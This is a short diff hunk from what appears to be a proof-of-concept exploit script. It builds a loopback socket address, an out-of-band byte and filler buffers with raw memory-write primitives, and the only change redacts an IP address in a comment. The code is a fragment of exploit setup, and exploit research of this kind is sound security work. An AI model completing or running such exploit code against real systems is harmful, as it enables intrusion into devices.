@@ -35,7 +35,7 @@ function poc_run() {
   write8(sa + 1, 2);                    // AF_INET
   write8(sa + 2, (P46_PORT >> 8) & 0xff);
   write8(sa + 3, P46_PORT & 0xff);
-  write32(sa + 4, 0x0100007f);          // 127.0.0.1
+  write32(sa + 4, 0x0100007f);          // <redacted-ip>
   const oob = malloc(1); write8(oob, 0x41);
   const filler = malloc(0x100); fill(filler, 0x100, 0x42);
   const sbytes = malloc(8); write32(sbytes, 0); write32(sbytes + 4, 0);
